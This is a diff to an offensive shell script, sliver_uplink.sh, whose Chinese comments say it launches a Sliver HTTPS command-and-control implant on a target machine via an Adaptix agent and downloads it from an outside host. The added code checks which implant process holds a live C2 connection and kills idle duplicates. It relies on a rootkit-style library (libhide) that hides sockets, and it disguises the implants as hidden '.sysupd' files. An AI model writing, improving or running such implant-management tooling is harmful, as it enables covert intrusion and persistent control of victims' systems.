@@ -1,5 +1,5 @@
 #!/bin/sh
-# sliver_uplink.sh v1.5 - 经 Adaptix agent 在目标机拉起 Sliver 植入体（HTTPS C2）
+# sliver_uplink.sh v1.7 - 经 Adaptix agent 在目标机拉起 Sliver 植入体（HTTPS C2）
 # 用法: sh sliver_uplink.sh [--url URL] [--bin PATH] [--dry-run]
 # 默认从 files.sweeper.channel 下载 gzip 版植入体（快）；curl/wget/python3 兜底。
 set -u
@@ -66,17 +66,49 @@ _implant_running() {
 }
 
 # 留 1 个、kill 多余（/tmp/.sysupd 与 /usr/local/lib/.sysupd 视为同一个 agent）
+# 该实例是否挂着 C2 活连接（ESTABLISHED tcp）；必须带 LDHIDE_BYPASS=1 跑（libhide 会藏 /proc/<pid>/fd 与 /proc/net/tcp 行）
+_conn_ok() {
+    _cp=$1
+    _ins=""
+    for _f in $(ls "/proc/$_cp/fd" 2>/dev/null); do
+        _l=$(readlink "/proc/$_cp/fd/$_f" 2>/dev/null) || continue
+        case "$_l" in socket:*) _i=${_l#socket:}; _i=${_i#\[}; _i=${_i%\]}; _ins="$_ins $_i " ;; esac
+    done
+    [ -n "$_ins" ] || return 1
+    for _mt in /proc/net/tcp /proc/net/tcp6; do
+        [ -r "$_mt" ] || continue
+        while read -r _sl _la _ra _st _q _tr _rt _uid _to _ino _rest; do
+            [ "$_st" = "01" ] || continue
+            case "$_ins" in *" $_ino "*) return 0 ;; esac
+        done < "$_mt"
+    done
+    return 1
+}
+
+# 只杀 idle 的重复；探不到任何活连接时不动手（避免误杀挂 session 的那条）
 _reap_implants() {
-    _keep=""
+    _all=""
     for _p in $(ls /proc 2>/dev/null); do
         case "$_p" in ''|*[!0-9]*) continue ;; esac
         _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
         case "${_t##*/}" in
             "$NAME"|"$NAME (deleted)")
                 [ "$_p" = "$$" ] && continue
-                if [ -z "$_keep" ]; then _keep="$_p"; else kill -9 "$_p" 2>/dev/null; fi ;;
+                _all="$_all $_p" ;;
         esac
     done
+    [ -n "$_all" ] || return 0
+    _conn=""
+    for _p in $_all; do _conn_ok "$_p" && _conn="$_conn $_p"; done
+    if [ -n "$_conn" ]; then
+        for _p in $_all; do
+            case " $_conn " in *" $_p "*) continue ;; esac
+            kill -9 "$_p" 2>/dev/null
+        done
+        echo "[sliver_uplink] reap conn=$(echo $_conn) all=$(echo $_all)"
+    else
+        echo "[sliver_uplink] connprobe=0 fallback=defer all=$(echo $_all)"
+    fi
 }
 
 log() { echo "[sliver_uplink] $*"; }
